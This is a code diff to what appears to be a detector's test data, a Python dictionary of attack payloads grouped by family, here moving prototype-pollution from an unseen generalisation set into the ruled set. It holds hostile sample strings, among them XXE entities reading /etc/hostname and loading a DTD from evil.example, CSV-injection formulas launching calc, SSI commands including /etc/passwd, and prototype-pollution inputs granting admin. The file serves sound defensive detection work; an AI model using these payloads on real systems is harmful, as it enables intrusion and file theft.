@@ -71,11 +71,14 @@ ADDED: dict[str, tuple[str, ...]] = {
                        "require('child_process').execSync('id')", "Runtime.getRuntime().exec(cmd)"),
     "xxe": ('<?xml version="1.0"?><!DOCTYPE d [<!ENTITY e SYSTEM "file:///etc/hostname">]><d>&e;</d>',
             '<!DOCTYPE x [<!ENTITY % p SYSTEM "http://evil.example/x.dtd"> %p;]>'),
+    # A rule, written after the family was first measured as unseen (the old payloads are not reused here).
+    "prototype-pollution": ("a[__proto__][b]=c", "x.__proto__.polluted=yes", "constructor[prototype][role]=admin",
+                            "user.constructor.prototype.isAdmin=true", "%5F%5Fproto%5F%5F[x]=1", "__pro__proto__to__[x]=1",
+                            '{"constructor": {"prototype": {"admin": true}}}', "a.b.__proto__.c"),
 }
 
 # Families that have NO rules and NO training data: the honest generalisation test.
 UNSEEN: dict[str, tuple[str, ...]] = {
-    "prototype-pollution": ("__proto__[admin]=true", '{"__proto__": {"isAdmin": true}}', "constructor.prototype.x=1"),
     "csv-injection": ("=cmd|' /C calc'!A0", '=HYPERLINK("http://evil.example","click")', "+1+cmd|' /C calc'!A0",
                       "@SUM(1+1)*cmd|' /C calc'!A0"),
     "ssi": ('<!--#exec cmd="ls" -->', '<!--#include virtual="/etc/passwd" -->'),
